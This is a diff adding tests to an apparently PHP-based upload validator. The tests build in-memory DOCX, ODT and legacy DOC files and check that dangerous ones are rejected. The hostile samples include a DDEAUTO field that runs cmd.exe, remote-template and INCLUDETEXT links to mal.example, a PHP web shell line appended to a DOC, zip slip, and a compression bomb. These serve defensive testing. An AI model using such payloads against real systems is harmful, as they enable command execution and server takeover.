@@ -6,6 +6,11 @@
  */
 declare(strict_types=1);
 
+// Sem WordPress: as funções de tradução devolvem o texto como está (o domínio usa __() para os textos)
+if (!function_exists('__')) {
+    function __(string $t, string $d = 'default'): string { return $t; }
+    function esc_html__(string $t, string $d = 'default'): string { return $t; }
+}
 spl_autoload_register(static function (string $c): void {
     $f = __DIR__ . '/../src/' . str_replace('\\', '/', substr($c, strlen('PortalSaberes\\'))) . '.php';
     if (str_starts_with($c, 'PortalSaberes\\') && is_file($f)) {
@@ -140,6 +145,97 @@ $recusa('livro.pdf', str_replace('%%EOF', "% $eicar\n%%EOF", $pdf), 'antivírus'
 $av->fora = true;
 $recusa('livro.pdf', $pdf, 'fora do ar');                                           // antivírus fora: recusa
 $av->fora = false;
+
+// ---------- Documentos de texto (DOCX, ODT, DOC) ----------
+/** Monta um ZIP com as partes dadas (nome => conteúdo). $senha cifra a primeira parte. */
+$zip = static function (array $partes, string $senha = '') use ($dir): string {
+    $c = "$dir/z" . bin2hex(random_bytes(4)) . '.zip';
+    $z = new ZipArchive();
+    $z->open($c, ZipArchive::CREATE);
+    foreach ($partes as $nome => $conteudo) {
+        $z->addFromString($nome, $conteudo);
+        if ($senha !== '') { $z->setEncryptionName($nome, ZipArchive::EM_AES_256, $senha); $senha = ''; }
+    }
+    $z->close();
+    $bytes = (string) file_get_contents($c);
+    unlink($c);
+    return $bytes;
+};
+$tiposDocx = '<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="xml" ContentType="application/xml"/>'
+    . '<Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/></Types>';
+$relsDocx = '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+    . '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/></Relationships>';
+$corpoDocx = static fn(string $p = '<w:p><w:r><w:t>Saber da aldeia</w:t></w:r></w:p>'): string
+    => '<?xml version="1.0"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body>' . $p . '</w:body></w:document>';
+$docx = static fn(array $extra = [], ?string $tipos = null, ?string $corpo = null) => $zip(['[Content_Types].xml' => $tipos ?? $tiposDocx, '_rels/.rels' => $relsDocx,
+    'word/document.xml' => $corpo ?? $corpoDocx()] + $extra);
+$relDoc = static fn(string $tipo, string $alvo) => '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+    . '<Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/' . $tipo . '" Target="' . $alvo . '" TargetMode="External"/></Relationships>';
+$odt = static fn(array $extra = [], string $conteudo = '<office:document-content><office:body><office:text><text:p>Saber</text:p></office:text></office:body></office:document-content>')
+    => $zip(['mimetype' => 'application/vnd.oasis.opendocument.text', 'content.xml' => $conteudo, 'META-INF/manifest.xml' => '<manifest:manifest/>'] + $extra);
+$u16 = static fn(string $t): string => mb_convert_encoding($t, 'UTF-16LE', 'UTF-8');
+// DOC de verdade (arquivo composto OLE, setores de 512): cabeçalho, 1 setor de FAT, diretório e um setor de conteúdo.
+// $texto entra no conteúdo (não no diretório), para provar que palavras do texto não contam como partes.
+$ole = static function (array $fluxos, string $texto = '') use ($u16): string {
+    $porSetor = 4;
+    $nDir = max(1, (int) ceil(count($fluxos) / $porSetor));
+    $fim = 0xFFFFFFFE;
+    $cab = "\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1" . str_repeat("\0", 16) . pack('vvvvv', 0x3E, 3, 0xFFFE, 9, 6) . str_repeat("\0", 10)
+        . pack('VVVVVVVVV', 1, 1, 0, 4096, $fim, 0, $fim, 0, 0);
+    $cab = substr($cab . pack('V', 0) . str_repeat("\xFF", 108 * 4), 0, 512);
+    $fat = [0xFFFFFFFD];
+    for ($i = 1; $i <= $nDir; $i++) {
+        $fat[] = $i < $nDir ? $i + 1 : $fim;
+    }
+    $fat[] = $fim; // setor de conteúdo
+    $fat = substr(pack('V*', ...$fat) . str_repeat("\xFF", 512), 0, 512);
+    $dir = '';
+    foreach ($fluxos as $i => $nome) {
+        $n = $u16($nome) . "\0\0";
+        $dir .= str_pad($n, 64, "\0") . pack('vCC', strlen($n), $i === 0 ? 5 : 2, 1) . str_repeat("\0", 60);
+    }
+    $dir = str_pad($dir, $nDir * 512, "\0");
+    return $cab . $fat . $dir . str_pad($u16($texto), 512, "\0");
+};
+
+foreach (['relatorio.docx' => [$docx(), 'docx'], 'Livro da Escola.DOCX' => [$docx(['word/_rels/document.xml.rels' => $relDoc('hyperlink', 'https://exemplo.org')]), 'docx'],
+    'texto.odt' => [$odt(), 'odt'], 'antigo.doc' => [$ole(['Root Entry', 'WordDocument', '1Table']), 'doc']] as $nome => [$bytes, $formato]) {
+    confere("válido $nome", $testar($nome, $bytes), [true, $formato, '']);  // link externo comum (hyperlink) pode
+}
+// Arquivos reais, gerados pelo LibreOffice (tests/fixtures)
+foreach (['doc', 'docx', 'odt'] as $ext) {
+    confere("válido real .$ext", $testar("real.$ext", (string) file_get_contents(__DIR__ . "/fixtures/documento.$ext")), [true, $ext, '']);
+}
+$recusa('relatorio.docx', $docx(['word/vbaProject.bin' => random_bytes(64)]), 'macro');                          // DOCM renomeado
+$recusa('relatorio.docx', $docx([], str_replace('document.main+xml', 'document.macroEnabled.main+xml', $tiposDocx)), 'macro');
+$recusa('relatorio.docx', $docx(['word/activeX/activeX1.xml' => '<ax/>']), 'macro');                             // controle ActiveX
+$recusa('relatorio.docx', $docx(['word/embeddings/oleObject1.bin' => random_bytes(64)]), 'objeto');              // objeto OLE embutido
+$recusa('relatorio.docx', $docx(['word/_rels/settings.xml.rels' => $relDoc('attachedTemplate', 'http://mal.example/m.dotm')]), 'internet'); // modelo remoto
+$recusa('relatorio.docx', $docx(['word/_rels/document.xml.rels' => $relDoc('oleObject', 'http://mal.example/x')]), 'internet');
+$recusa('relatorio.docx', $docx([], null, $corpoDocx('<w:p><w:r><w:instrText> DDEAUTO c:\\\\windows\\\\cmd.exe "/c calc"</w:instrText></w:r></w:p>')), 'DDE');
+$recusa('relatorio.docx', $zip(['[Content_Types].xml' => $tiposDocx, 'word/document.xml' => $corpoDocx()], 'segredo'), 'senha');
+$recusa('relatorio.docx', $docx(['../../fora.txt' => 'x']), 'defeito');                                           // sai da pasta (zip slip)
+$recusa('relatorio.docx', $docx(['word/media/bomba.xml' => str_repeat("\0", 40 * 1024 * 1024)]), 'grande demais');       // bomba de compressão
+$recusa('relatorio.docx', substr($docx(), 0, 200), '');                                                           // pacote cortado
+$recusa('pacote.docx', $zip(['leiame.txt' => 'não é documento']), 'não é aceito');                               // ZIP comum com nome de DOCX
+$recusa('relatorio.pdf', $docx(), 'o conteúdo é documento de texto');                                            // extensão trocada
+$recusa('texto.odt', $odt(['Basic/Standard/Module1.xml' => '<script:module/>']), 'macro');
+$recusa('texto.odt', $odt([], '<office:document-content><office:event-listeners><script:event-listener script:event-name="dom:load"/></office:event-listeners></office:document-content>'), 'roda sozinho');
+$recusa('texto.odt', $odt(['Object 1/content.xml' => '<x/>']), 'objeto');
+$recusa('antigo.doc', $ole(['Root Entry', 'WordDocument', 'Macros', 'VBA', '_VBA_PROJECT']), 'macro');
+$recusa('antigo.doc', $ole(['Root Entry', 'WordDocument', 'ObjectPool']), 'objeto');
+$recusa('antigo.doc', $ole(['Root Entry', 'Workbook']), 'não é um documento do Word');                          // planilha com nome de DOC
+$recusa('antigo.doc', $ole(['Root Entry', 'WordDocument']) . "<?php system(\$_GET['c']); ?>", 'código');          // PHP colado no fim
+confere('válido: texto do DOC com a palavra Macros não é macro', $testar('planilhas.doc', $ole(['Root Entry', 'WordDocument', '1Table'], 'Como gravar Macros e usar ObjectPool')), [true, 'doc', '']);
+$recusa('antigo.doc', $ole(['Root Entry', 'WordDocument', '1Table', 'Data', 'SummaryInformation', '_VBA_PROJECT_CUR']), 'macro'); // diretório em 2 setores
+$recusa('antigo.doc', "\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1" . random_bytes(1024), '');                                   // cabeçalho OLE e lixo
+// DOCX: documento importado (altChunk), RTF no pacote e DDE picado em pedaços
+$recusa('relatorio.docx', $docx(['word/afchunk.rtf' => '{\\rtf1 {\\object}}']), 'objetos');
+$recusa('relatorio.docx', $docx(['word/_rels/document.xml.rels' => '<Relationships><Relationship Id="rId8" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/aFChunk" Target="parte.xml"/></Relationships>']), 'objetos');
+$recusa('relatorio.docx', $docx([], null, $corpoDocx('<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText>DD</w:instrText></w:r><w:r><w:instrText>EAUTO c:\\cmd.exe</w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p>')), 'DDE');
+$recusa('relatorio.docx', $docx([], null, $corpoDocx('<w:p><w:fldSimple w:instr=" INCLUDETEXT &quot;http://mal.example/x&quot;"/></w:p>')), 'DDE');
+confere('válido: campo comum (página) passa', $testar('relatorio.docx', $docx([], null, $corpoDocx('<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText> PAGE </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p>'))), [true, 'docx', '']);
+confere('detecta zip sem conteúdo como nada', Formato::detectar("PK\x03\x04" . str_repeat("\0", 26)), null);
 
 // Tamanho anunciado diferente do recebido (envio truncado ou forjado)
 $c = "$dir/t"; file_put_contents($c, $png);
